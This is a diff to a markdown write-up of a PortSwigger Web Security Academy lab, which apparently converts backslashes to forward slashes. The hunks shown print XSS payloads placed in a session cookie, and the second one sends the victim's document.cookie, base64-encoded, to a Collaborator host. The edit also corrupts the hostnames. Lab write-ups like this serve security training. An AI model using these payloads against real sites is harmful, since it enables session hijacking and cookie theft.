@@ -1,4 +1,4 @@
----
+﻿---
 description: >-
   Analysis of Non-standard Data Structures notes for PortSwigger Web Security Academy labs, including exploitation workflow, payload testing, Burp Suite validation, and remediation context.
 icon: suitcase
@@ -29,7 +29,7 @@ layout:
 
 **Lab Background**
 
-This lab contains a vulnerability that is difficult to identify manually because it is located in a **non-standard data structure**. \
+This lab contains a vulnerability that is difficult to identify manually because it is located in a **non-standard data structure**. /
 The objective is to use **Burp Scanner**, in particular the **Scan selected insertion point** functionality, to detect vulnerability, and then manually exploit it to **remove user `carlos`**.
 
 Identifier provided:
@@ -72,7 +72,7 @@ Example of initial payload detected:
 
 {% code overflow="wrap" %}
 ```bash
-Cookie: session='"><svg/onload=fetch`//uqo5wxufqik239ij6afcc710crik6hu6.oastify\.oastify.com`>:7eQqV1q8zph4P71fADS843xTb5B9ev5V
+Cookie: session='"><svg/onload=fetch`//uqo5wxufqik239ij6afcc710crik6hu6.oastify/.oastify.com`>:7eQqV1q8zph4P71fADS843xTb5B9ev5V
 ```
 {% endcode %}
 
@@ -82,7 +82,7 @@ We adapt the payload to extract `document.cookie` content to our Collaborator se
 
 {% code overflow="wrap" %}
 ```bash
-Cookie: session='"><svg/onload=fetch(`//uqo5wxufqik239ij6afcc710crik6hu6\.oastify.com/${btoa(document.cookie)}`)>:7eQqV1q8zph4P71fADS843xTb5B9ev5V
+Cookie: session='"><svg/onload=fetch(`//uqo5wxufqik239ij6afcc710crik6hu6/.oastify.com/${btoa(document.cookie)}`)>:7eQqV1q8zph4P71fADS843xTb5B9ev5V
 ```
 {% endcode %}
 
